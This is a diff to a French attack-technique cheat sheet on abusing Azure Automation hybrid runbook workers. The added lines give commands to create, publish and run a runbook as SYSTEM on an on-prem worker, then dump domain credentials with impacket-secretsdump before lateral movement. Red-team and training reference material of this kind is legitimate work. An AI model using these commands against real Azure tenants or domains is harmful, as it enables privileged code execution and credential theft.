@@ -51,5 +51,7 @@ sections:
       - "**Parade** : rôles Automation restreints, workers épinglés et surveillés (EDR), runbooks sous revue de code."
   - titre: Outils
     points:
-      - "Portail Azure → Automation → Runbooks ; ou `Az` PowerShell (`Start-AzAutomationRunbook`)."
-      - "Chaîne vers l'AD : `secretsdump` local, mouvement latéral (voir fiches dédiées)."
+
+      - "Portail Azure → Automation → Runbooks, ou `New-AzAutomationRunbook -Name 'x' -Type PowerShell -AutomationAccountName <compte> -ResourceGroupName <rg>`, `Import-AzAutomationRunbook -Path .\\x.ps1 -Name x -Type PowerShell -Published -AutomationAccountName <compte> -ResourceGroupName <rg>`, `Publish-AzAutomationRunbook -Name x -AutomationAccountName <compte> -ResourceGroupName <rg>`."
+      - "Exécuter sur un Worker hybride : `Start-AzAutomationRunbook -Name x -AutomationAccountName <compte> -ResourceGroupName <rg> -RunOn <groupe_de_workers_hybrides> -Wait` — le script tourne sur le serveur on-prem, souvent en SYSTEM."
+      - "Chaîne vers l'AD : le worker est un serveur du domaine ; dump local puis mouvement latéral (`impacket-secretsdump -use-vss domaine.lab/administrateur:motdepasse@10.0.0.30`, fiches dédiées)."
